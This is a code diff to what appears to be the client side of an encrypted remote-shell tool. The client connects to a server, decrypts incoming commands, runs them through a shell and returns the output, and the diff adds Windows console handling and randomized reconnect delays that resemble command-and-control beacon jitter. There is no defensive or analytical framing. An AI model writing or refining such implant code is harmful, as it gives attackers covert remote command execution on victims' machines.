@@ -1,8 +1,4 @@
-import socket
-import subprocess
-import time
-import sys
-import os
+import socket, subprocess, time, sys, os, random, locale
 from crypto_utils import encrypt_message, decrypt_message, generate_key
 
 
@@ -139,7 +135,7 @@ def client_listen(host=server_host):
                         break
                         
                     cmd_bytes = decrypt_message(KEY, raw_data)
-                    cmd = cmd_bytes.decode('utf-8', errors='ignore')
+                    cmd = cmd_bytes.decode('utf-8')
 
                     if cmd.strip() == '':
                         continue
@@ -226,10 +222,9 @@ def client_listen(host=server_host):
 
                     else:
                         try:
-                            output = subprocess.run(cmd, shell=True, capture_output=True, timeout=5)
-                            result = output.stdout + output.stderr
-                            if not result:
-                                result = b'[+] Done\n'
+                            full_cmd = f"chcp 65001 > nul && ({cmd})" if os.name == 'nt' else cmd
+                            output = subprocess.run(full_cmd, shell=True, capture_output=True, timeout=5)
+                            result = (output.stdout + output.stderr) or b'[+] Done\n'
 
                         except subprocess.TimeoutExpired:
                             result = '[!] Error: Command execution timeout exceeded \n'.encode('utf-8')
@@ -239,11 +234,12 @@ def client_listen(host=server_host):
 
                         send_result(client, KEY, result)
 
-                except Exception:
+                except Exception as e:
+                    print(e)
                     break
 
         except (socket.error, ConnectionRefusedError):
-            time.sleep(10)
+            time.sleep(random.randint(2, 12))
             continue
    
     try:
